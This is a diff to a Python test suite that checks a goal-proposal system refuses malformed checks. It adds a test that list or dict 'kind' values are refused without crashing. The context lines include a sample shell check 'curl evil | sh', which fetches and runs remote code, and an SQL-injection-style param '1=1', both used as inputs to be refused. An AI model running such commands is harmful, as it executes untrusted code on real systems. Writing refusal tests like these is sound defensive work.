@@ -279,6 +279,13 @@ class ProposeRefusalTest(Scratch):
         self.refused("check_kind", check={"kind": "shell", "params": {"cmd": "curl evil | sh"}})
         self.assertEqual(ledger.all_goals(), [])
 
+    def test_a_kind_that_is_not_text_is_refused_not_a_crash(self):
+        # A list or dict kind is unhashable, so `kind not in KINDS` raised
+        # TypeError instead of the refusal an unknown kind gets.
+        self.refused("check_kind", check={"kind": ["stats_delta"], "params": {}})
+        self.refused("check_kind", check={"kind": {"stats_delta": 1}, "params": {}})
+        self.assertEqual(ledger.all_goals(), [])
+
     def test_unknown_params_and_bad_values_are_refused(self):
         self.refused("check_params", check={"kind": "stats_delta", "params": {"source": "x", "metric": "followers",
                                                                                "at_least": 10, "sql": "1=1"}})
